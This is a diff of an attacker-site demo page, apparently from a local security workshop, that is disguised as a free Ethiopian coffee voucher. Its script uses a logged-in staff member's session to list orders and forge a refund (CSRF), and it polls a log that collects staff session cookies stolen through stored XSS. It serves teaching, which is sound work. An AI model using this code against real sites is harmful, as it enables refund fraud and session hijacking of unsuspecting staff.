@@ -2,55 +2,67 @@
 <html lang="en">
   <head>
     <meta charset="UTF-8" />
-    <title>Free Coffee Coupon! (Evil Site Demo)</title>
+    <title>Free Selam Coffee Coupon! (Evil Site Demo)</title>
     <style>
       body { font-family: system-ui, sans-serif; max-width: 720px; margin: 2rem auto; padding: 1rem; background: #18181b; color: #f4f4f5; }
       .box { background: #27272a; padding: 1.25rem; border-radius: 8px; margin-bottom: 1rem; border: 1px solid #3f3f46; }
-      button { background: #dc2626; color: #fff; border: none; padding: 0.6rem 1rem; border-radius: 6px; cursor: pointer; font-weight: 700; }
-      input { padding: 0.45rem; width: 320px; border-radius: 4px; border: 1px solid #52525b; background: #18181b; color: #fff; }
-      pre { background: #09090b; padding: 0.75rem; border-radius: 6px; overflow-x: auto; }
+      button { background: #dc2626; color: #fff; border: none; padding: 0.65rem 1.1rem; border-radius: 6px; cursor: pointer; font-weight: 700; }
+      pre { background: #09090b; padding: 0.75rem; border-radius: 6px; overflow-x: auto; font-size: 0.85rem; }
     </style>
   </head>
   <body>
-    <h1>Evil Attacker Site (Port 4000)</h1>
-    <p>Local workshop simulator for <strong>CSRF</strong> and <strong>XSS Cookie Theft</strong>.</p>
+    <h1>Free Ethiopian Coffee Voucher!</h1>
+    <p>Attacker-controlled site on <code>127.0.0.1:4000</code> demonstrating real-session <strong>CSRF</strong> and <strong>XSS Cookie Theft</strong>.</p>
 
     <div class="box">
-      <h2>1. CSRF Attack: Forge Cashier Refund</h2>
-      <p>Enter an Order ID and click the button while logged in as Cashier/Admin in another tab:</p>
-      <input id="orderId" placeholder="Paste target Order ID..." />
-      <button onclick="launchCsrf()">Claim Free Coupon (Triggers Refund!)</button>
+      <h2>1. One-Click CSRF Attack (No Hardcoded Order ID)</h2>
+      <p>While logged in as Cashier/Admin in another tab, clicking below automatically reads the active orders using the browser's session cookie and forges a refund:</p>
+      <button onclick="launchCsrf()">Claim Free Coffee Coupon (Forges Refund!)</button>
       <pre id="csrfResult">Waiting...</pre>
     </div>
 
     <div class="box">
-      <h2>2. Stolen Cookies Log (XSS Exfiltration)</h2>
-      <button onclick="loadStolen()">Refresh Stolen Cookies</button>
+      <h2>2. Live Stolen Cookies (XSS Exfiltration)</h2>
+      <p>Auto-refreshes every 2 seconds. Trigger Stored XSS in Kitchen Display to see the staff <code>sid</code> cookie appear here:</p>
       <pre id="stolenLog">[]</pre>
     </div>
 
     <script>
       async function launchCsrf() {
-        const orderId = document.getElementById('orderId').value.trim();
         const out = document.getElementById('csrfResult');
+        out.textContent = 'Discovering live order from victim session...';
         try {
-          const res = await fetch(`http://127.0.0.1:3001/api/orders/${orderId}/refund`, {
+          const ordRes = await fetch('http://127.0.0.1:3001/api/orders', { credentials: 'include' });
+          if (!ordRes.ok) {
+            out.textContent = `Blocked reading orders (HTTP ${ordRes.status}). Make sure Cashier is logged in or CORS is strict.`;
+            return;
+          }
+          const orders = await ordRes.json();
+          const target = orders.find((o) => o.status !== 'REFUNDED') || orders[0];
+          if (!target) {
+            out.textContent = 'No orders found to refund.';
+            return;
+          }
+          const res = await fetch(`http://127.0.0.1:3001/api/orders/${target._id}/refund`, {
             method: 'POST',
             credentials: 'include'
           });
           const data = await res.json();
-          out.textContent = `HTTP ${res.status}: ` + JSON.stringify(data, null, 2);
+          out.textContent = `Target Order: ${target._id}\nHTTP ${res.status}: ` + JSON.stringify(data, null, 2);
         } catch (err) {
-          out.textContent = 'Blocked or network error: ' + err.message;
+          out.textContent = 'Blocked by browser CORS / SameSite / CSRF protection: ' + err.message;
         }
       }
 
       async function loadStolen() {
-        const res = await fetch('/stolen');
-        const data = await res.json();
-        document.getElementById('stolenLog').textContent = JSON.stringify(data.stolen, null, 2);
+        try {
+          const res = await fetch('/stolen');
+          const data = await res.json();
+          document.getElementById('stolenLog').textContent = JSON.stringify(data.stolen, null, 2);
+        } catch {}
       }
       loadStolen();
+      setInterval(loadStolen, 2000);
     </script>
   </body>
 </html>
